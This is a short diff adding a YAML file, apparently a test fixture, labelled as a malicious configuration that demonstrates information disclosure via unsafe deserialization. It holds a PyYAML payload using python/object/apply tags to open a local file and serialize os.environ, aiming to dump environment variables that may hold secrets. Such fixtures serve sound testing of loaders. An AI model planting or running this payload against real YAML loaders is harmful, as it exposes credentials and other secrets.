@@ -1,0 +1,12 @@
+# Malicious configuration that attempts to access environment variables
+# This demonstrates information disclosure via unsafe deserialization.
+
+!!python/object/apply:builtins.open
+args: ['data/env_dump.txt', 'w']
+kwds:
+  encoding: utf-8
+state: !!python/object/apply:str
+  args:
+  - !!python/object/apply:builtins.list
+    args:
+    - !!python/object/apply:os.environ.items
